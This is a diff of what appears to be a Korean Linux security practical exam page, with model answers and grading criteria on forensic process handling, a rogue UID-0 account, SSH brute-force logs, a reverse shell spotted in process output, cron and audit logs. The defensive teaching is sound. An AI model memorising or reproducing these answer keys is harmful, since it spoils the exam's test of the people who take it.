     <p><span class="ans-key">모범답안</span> 이유: 프로세스가 끝나면 메모리 내용, 네트워크 연결 상태, 열린 파일 목록, 그리고 디스크에서 지워진 실행 파일(/proc/PID/exe로만 남은 것)이 함께 사라져 원인 분석과 증거 확보가 불가능해진다. 순서: ① <code>kill -STOP PID</code>로 멈춘다 ② <code>ls -l /proc/PID/exe /proc/PID/cwd</code>, <code>tr '\0' ' ' &lt; /proc/PID/cmdline</code>로 실행 파일과 명령줄 확인 ③ <code>cp /proc/PID/exe</code>로 실행 파일 확보와 해시 기록 ④ <code>lsof -p PID</code>, <code>ss -tnp</code>로 열린 파일·연결 기록(필요하면 메모리 덤프) ⑤ 부모 프로세스·예약 작업 등 재실행 경로 확인 ⑥ 출발지 차단 후 <code>kill -9 PID</code>.</p>
     <ul><li>채점 기준: 이유(휘발성 증거 소실) 4점, STOP으로 멈춤 2점, 실행 파일·명령줄 확보 2점, 연결·열린 파일 기록 2점, 재실행 경로 확인 후 종료 2점.</li></ul>
     <p>해설: 디지털 포렌식(Digital Forensics)의 휘발성 순서(Order of Volatility) 원칙에 따라 사라지기 쉬운 것(메모리, 프로세스, 연결)부터 수집한다. SIGSTOP은 프로세스가 가로챌 수 없어 악성 프로그램이 정지를 막지 못한다. cron 같은 재실행 경로를 남겨 두면 종료해도 곧 다시 실행된다.</p>
   </details>
 </section>
 
-<h2>실무형 (28~32)</h2>
+<h2 id="p3">실무형 (28~32)</h2>
 
 <section class="q" id="q28">
   <div class="q-head"><span class="q-no">28</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">계정 점검</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
@@ -383,7 +393,7 @@ test::20500:0:99999:7:::</code></pre>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span></p>
     <ol class="steps">
       <li><strong>sysadm의 UID가 0</strong>(passwd ③=0): root와 같은 권한의 계정이 하나 더 있다. 생성 경위 확인 후 <code>userdel -r sysadm</code> 또는 <code>usermod -u 1005 sysadm</code>.</li>
@@ -418,7 +428,7 @@ Dec  7 02:33:10 web02 sudo[1731]:      dev : user NOT in sudoers ; TTY=pts/0 ; P
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span></p>
     <ol class="steps">
       <li>SSH 무차별 대입(사전 대입) 공격. 같은 IP 198.51.100.23에서 약 20분 동안 oracle·root·dev 등 여러 계정에 수백 회 패스워드 실패가 반복되었고, 존재하지 않는 계정(Invalid user)도 시도했다.</li>
@@ -453,7 +463,7 @@ lrwxrwxrwx. 1 root root 0 Dec  7 11:20 /proc/8120/exe -&gt; /var/tmp/.s/x (delet
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span></p>
     <ul>
       <li><strong>7712 — 리버스 셸</strong>: ① DB 데몬 mysqld(990)의 자식으로 대화형 셸(<code>sh -i</code>)이 떠 있다. DB 서버 프로세스가 셸을 띄울 이유가 없다. ② 그 셸의 표준 입력·출력·오류(fd 0·1·2)가 외부 198.51.100.23:9001과의 TCP 연결에 붙어 있다. ③ 서비스 계정 mysql로 실행되고 단말이 없다(TTY ?).</li>
@@ -487,7 +497,7 @@ ls: cannot access '/etc/cron.allow': No such file or directory
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span></p>
     <ol class="steps">
       <li>매주 일요일 01시 15분, root 권한으로 실행한다(/etc/cron.d 형식의 여섯째 칸이 실행 계정).</li>
@@ -515,7 +525,7 @@ type=CWD msg=audit(1796612405.221:7781): cwd="/home/dev"</code></pre>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
   <div class="write-lines"></div>
-  <details class="ans"><summary>정답과 해설</summary>
+  <details class="ans"><summary>모범답안과 해설</summary>
     <p><span class="ans-key">모범답안</span></p>
     <ol class="steps">
       <li>dev. 근거 필드는 auid=1002(로그인 UID). uid·euid=0은 su·sudo 등으로 얻은 현재 권한일 뿐이다.</li>
@@ -528,7 +538,7 @@ type=CWD msg=audit(1796612405.221:7781): cwd="/home/dev"</code></pre>
   </details>
 </section>
 
-<h2>빠른 정답표</h2>
+<h2 id="p4">빠른 정답표</h2>
 
 <div class="tbl-wrap"><table>
 <thead><tr><th class="c">번호</th><th class="c">유형</th><th>핵심 답</th></tr></thead>
